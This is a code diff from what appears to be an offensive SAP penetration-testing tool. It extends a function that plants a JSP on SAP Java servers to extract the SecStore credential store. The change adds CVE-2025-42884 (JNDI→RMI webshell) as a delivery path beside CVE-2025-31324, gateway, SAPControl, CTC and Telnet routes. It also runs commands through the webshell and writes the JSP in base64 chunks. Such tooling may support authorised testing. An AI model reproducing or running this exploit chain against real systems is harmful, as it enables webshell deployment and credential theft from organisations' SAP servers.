@@ -37,7 +37,9 @@ from sapmap_errors import format_rfc_exception
 from sapmap_exploit import (
     execute_gw_command,
     execute_cve_2025_31324_via_shell,
+    execute_cve_2025_42884_via_shell,
     drop_cve_2025_31324_shell,
+    _cve_42884_available,
     _resolve_java_admin_creds,
     _telnet_deploy_available,
     _ctc_deploy_available,
@@ -94,41 +96,46 @@ def extract_java_secstore(node: SAPNode, state: SAPMAPState) -> dict:
     #   2. java_http service from any instance — guaranteed plain HTTP.
     #   3. java_https service — fall back to HTTPS scheme.
     #   4. 5NN00 derived from instance number — assume HTTP.
+    # Issue #255 — host AND port from the OWNING instance (previously
+    # jsp_host at L188 was node.ip, paired with an instance-derived port
+    # — wrong box on a multi-host node).  jsp_host_from_helper is used
+    # to build jsp_url below, EXCEPT when the SAPControl-pivot override
+    # fires (deliberate multi-host escape hatch — see below).
+    #
+    # Adversarial review of the first #255 cut caught: delegating the
+    # NOT-vulnerable fallback to a helper that trusted cve_2025_31324_port
+    # (recorded by the scanner for display even when not vulnerable)
+    # silently promoted HTTPS on patched Java nodes and tripped the
+    # Connection-reset trap that test_java_secstore_url_scheme exists
+    # to prevent.  Keep the CVE-scalar lookup STRICTLY guarded by
+    # cve_2025_31324_vulnerable; the shared helper is now
+    # label+convention-only.
+    from sapmap_exploit import _find_java_http_endpoint, _host_for_port
     jsp_scheme = "http"
     http_port = 0
+    jsp_host_from_helper = ""
     if node.cve_2025_31324_vulnerable:
         http_port = getattr(node, "cve_2025_31324_port", 0) or 0
         # The CVE probe records whether it used HTTPS.  Use that as
         # the authoritative source so the URL scheme matches.
         if http_port and getattr(node, "cve_2025_31324_https", False):
             jsp_scheme = "https"
+    if http_port:
+        # Pull the host that OWNS this CVE-recorded port, so the JSP
+        # URL below targets the real box.  Falls back to node.ip when
+        # the scanner didn't backfill inst.ports (pre-#255 behaviour).
+        jsp_host_from_helper = _host_for_port(node, http_port)
     if not http_port:
         # Prefer plain HTTP — avoids cert verification headaches and
         # the "Connection reset" failure mode when the JSP probe hits
-        # the TLS port unencrypted.
-        for inst in node.instances:
-            for p, svc in inst.ports.items():
-                if svc == "java_http":
-                    http_port = p; break
-            if http_port: break
-    if not http_port:
-        # Only HTTPS port known — use https:// scheme.
-        for inst in node.instances:
-            for p, svc in inst.ports.items():
-                if svc == "java_https":
-                    http_port = p
-                    jsp_scheme = "https"
-                    break
-            if http_port: break
-    if not http_port:
-        for inst in node.instances:
-            try:
-                nr = int(inst.instance_nr)
-            except (ValueError, TypeError):
-                continue
-            candidate = 50000 + nr * 100
-            if candidate in inst.ports:
-                http_port = candidate; break
+        # the TLS port unencrypted.  Helper is now label+convention
+        # only (no CVE-scalar trust) so this preserves the pre-#255
+        # java_http-before-java_https preference on a patched node.
+        _h, _p, _https = _find_java_http_endpoint(node, prefer="http")
+        if _p:
+            http_port = _p
+            jsp_host_from_helper = _h
+            jsp_scheme = "https" if _https else "http"
     # SAPControl pivot fallback: when Test Connection landed a
     # SAPControl OSExecute pivot on this node, the pivot's URL
     # points at 5NN13/14 — the Java HTTP port for THAT instance
@@ -161,14 +168,26 @@ def extract_java_secstore(node: SAPNode, state: SAPMAPState) -> dict:
     java_inst = (java_inst_port - 50000) // 100
 
     # Pick delivery path (CVE-31324 > GW > SAPControl OSExecute >
-    # CTC > Telnet).  SAPControl OSExecute goes after GW because
-    # GW+SXPG typically reaches _deploy_jsp_via_gw's exec channel
+    # CVE-2025-42884 > CTC > Telnet).  SAPControl OSExecute goes after GW
+    # because GW+SXPG typically reaches _deploy_jsp_via_gw's exec channel
     # too — but when neither classical vuln applies, the operator's
-    # verified Type-G pivot is the intended route.
+    # verified Type-G pivot is the intended route.  CVE-2025-42884 (Java
+    # EP PCM JNDI→RMI → JSP webshell) is Windows-only and slots in before
+    # the admin-credential-dependent CTC/telnet paths: on a 42884-only
+    # Java-only box with /ctc/ConfigServlet removed and no telnet,
+    # 42884 is the ONLY deploy path — the exact SJJ case where this
+    # function used to strand.  Mirrors _ensure_java_db_jsp's chain.
     use_cve = node.cve_2025_31324_vulnerable
     use_gw  = node.gw_vulnerable
     use_sapcontrol = (not use_cve) and (not use_gw) and bool(
         getattr(node, "_cached_sapcontrol_pivot", None))
+    _os_lc = (node.os_type or "").lower()
+    _os_windowsish = (not _os_lc) or ("windows" in _os_lc) or ("nt" in _os_lc)
+    use_cve_42884 = (
+        (not use_cve) and (not use_gw) and (not use_sapcontrol)
+        and _cve_42884_available()
+        and bool(getattr(node, "cve_2025_42884_vulnerable", False))
+        and _os_windowsish)
     use_ctc    = (not use_cve) and (not use_gw) and (not use_sapcontrol) \
                     and _ctc_deploy_available(node)
     use_telnet = (not use_cve) and (not use_gw) and (not use_sapcontrol) \
@@ -185,7 +204,15 @@ def extract_java_secstore(node: SAPNode, state: SAPMAPState) -> dict:
     # deploy via SAPControl OSExecute.  Operator-reported JP1: pivot
     # at srv01jp1aas → JSP written to AAS's disk → URL rebuilt with
     # srv01jp1pas (node.hostname) hit the wrong ICM and got 404.
-    jsp_host = node.ip or node.hostname
+    # Issue #255 — prefer the owning-instance host we resolved above
+    # (jsp_host_from_helper) over node.ip, so a multi-host node's JSP
+    # URL targets the real box that hosts the Java HTTP port.  The
+    # SAPControl-pivot override below still wins — that's a deliberate
+    # multi-host escape hatch for a cluster where the pivot host owns
+    # the disk the JSP lands on (operator-reported JP1: pivot at
+    # srv01jp1aas → JSP on AAS disk → URL via srv01jp1pas hit the
+    # wrong ICM, got 404).
+    jsp_host = jsp_host_from_helper or node.ip or node.hostname
     _sc_pivot = getattr(node, "_cached_sapcontrol_pivot", None) or {}
     if _sc_pivot.get("url"):
         try:
@@ -254,6 +281,7 @@ def extract_java_secstore(node: SAPNode, state: SAPMAPState) -> dict:
     delivery = ("CVE-2025-31324" if use_cve
                 else "GW SAPXPG"  if use_gw
                 else "SAPControl OSExecute" if use_sapcontrol
+                else "CVE-2025-42884 (JNDI→RMI webshell)" if use_cve_42884
                 else "CTC ConfigServlet (UME admin)" if use_ctc
                 else "Telnet (UME admin)" if use_telnet
                 else "NONE")
@@ -299,15 +327,44 @@ def extract_java_secstore(node: SAPNode, state: SAPMAPState) -> dict:
             return result
         print(f"[+] {node.sid}:   wrote {w.get('bytes_written', 0)} bytes "
               f"via {w.get('method', 'gw')}")
-    elif use_ctc or use_telnet:
-        # Post-RECON paths both depend on a cached UME admin.  Try CTC
-        # first (cheap HTTP, reuses the port we already hit for RECON),
-        # fall through to Telnet if CTC is not present — important for
-        # hardened targets like PI-minimum builds that have removed
-        # /ctc/ConfigServlet but still run the admin console on
-        # 5NN08 (reachable via SSH tunnel + telnet_override).
+    elif use_cve_42884 or use_ctc or use_telnet:
+        # Java-native + post-RECON deploy paths, tried in reliability order
+        # with fall-through on failure (the multi-method-chain convention,
+        # mirroring the same chain in _ensure_java_db_jsp added by PR #293):
+        #   1. CVE-2025-42884 webshell — unauth, no admin endpoint needed.
+        #      execute_cve_2025_42884_via_shell re-drops via 42884 when
+        #      the cached shell is stale, and drop_cve_2025_42884_shell
+        #      backfills node.cve_2025_31324_port + node.cve_2025_31324_shells,
+        #      so write_file_via_shell works unchanged.
+        #   2. CTC ConfigServlet (UME admin) — HTTP, same port as RECON.
+        #   3. Telnet (UME admin) — for hardened targets that removed
+        #      /ctc/ConfigServlet.
         attempted = []
-        if use_ctc:
+        r = None
+        if use_cve_42884:
+            attempted.append("CVE-42884")
+            from sap_cve_2025_31324 import write_file_via_shell
+            execute_cve_2025_42884_via_shell(
+                node, "cmd.exe /C echo sapmap_prime")
+            if getattr(node, "cve_2025_31324_shells", None):
+                shell_url = node.cve_2025_31324_shells[-1]["url"]
+                print(f"[*] {node.sid}:   write via     : CVE-42884 "
+                      f"webshell @ {shell_url}")
+                w = write_file_via_shell(
+                    shell_url, target_path,
+                    _ss.SECSTORE_JSP.encode("utf-8"))
+                if w.get("success"):
+                    print(f"[+] {node.sid}:   wrote "
+                          f"{w.get('chunks_written', 0)} chunk(s) of "
+                          f"base64 via CVE-42884 webshell")
+                    r = w
+                else:
+                    print(f"[!] {node.sid}: CVE-42884 SecStore JSP write "
+                          f"failed: {w.get('error')}")
+            else:
+                print(f"[!] {node.sid}: CVE-2025-42884 webshell "
+                      f"unavailable — trying post-RECON paths")
+        if (not r or not r.get("success")) and use_ctc:
             attempted.append("CTC")
             r = _deploy_jsp_via_ctc(node, _ss.SECSTORE_JSP.encode("utf-8"),
                                       target_path, label="SecStore JSP")
@@ -318,8 +375,6 @@ def extract_java_secstore(node: SAPNode, state: SAPMAPState) -> dict:
                 print(f"[!] {node.sid}: CTC deploy failed: "
                       f"{r.get('error', '?')}")
                 r = None
-        else:
-            r = None
         if (not r or not r.get("success")) and _telnet_deploy_available(node):
             attempted.append("Telnet")
             print(f"[*] {node.sid}: falling back to Telnet (UME admin) …")
@@ -344,7 +399,8 @@ def extract_java_secstore(node: SAPNode, state: SAPMAPState) -> dict:
         node.java_deploy_blocked = False
     else:
         result["error"] = ("no deployment path "
-                           "(need CVE-2025-31324, GW vuln, or a UME admin "
+                           "(need CVE-2025-31324, CVE-2025-42884, GW vuln, "
+                           "SAPControl OSExecute pivot, or a UME admin "
                            "user created via RECON)")
         return result
 
